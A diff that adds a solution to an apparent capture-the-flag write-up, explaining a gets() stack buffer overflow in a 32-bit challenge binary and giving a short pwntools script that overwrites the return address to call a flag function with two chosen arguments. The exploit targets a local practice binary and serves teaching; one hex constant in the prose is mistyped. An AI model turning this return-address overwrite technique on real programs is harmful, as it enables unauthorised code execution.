@@ -48,5 +48,34 @@ int main(int argc, char **argv){
 }
 ```
 # Solution
-update later
+You can see the flag function in source code. This function print out the flag if arg1 == 0xdeadbeef and arg2 == 0xcoded00d. So our target is call the flag function with two parameters  arg1 = 0xdeadbeef and arg2 = 0xcoded00d.
+
+In vuln() , the gets() let us input without checking the boundary. So we can simply overwrite the return address of vuln(). You can change the return address of vuln() to the flag address. 
+
+```
+payload = 'a'*offset + flag_add
+```
+
+In 32 bits system , when a function is called by main, the parameters is push on stack at ebp-8, ebp-c,... ( debug to see clearly). 
+
+So, we want to call the flag with 2 parameters, the payload must be: 
+```
+payload = 'a'*offset + flag_add + [4 bytes return address] + [4 bytes arg1] + [4 bytes arg2]
+```
+# Code exploit
+```
+from pwn import *
+
+s = process('./vuln')
+raw_input('debug')
+flag = 0x80485e6 
+main = 0x80486b5 
+payload = 'a'*0xbc
+payload += p32(flag)
+payload += p32(main)
+payload += p32(0xDEADBEEF)
+payload += p32(0xC0DED00D)
+s.sendline(payload)
+s.interactive()
+```
 
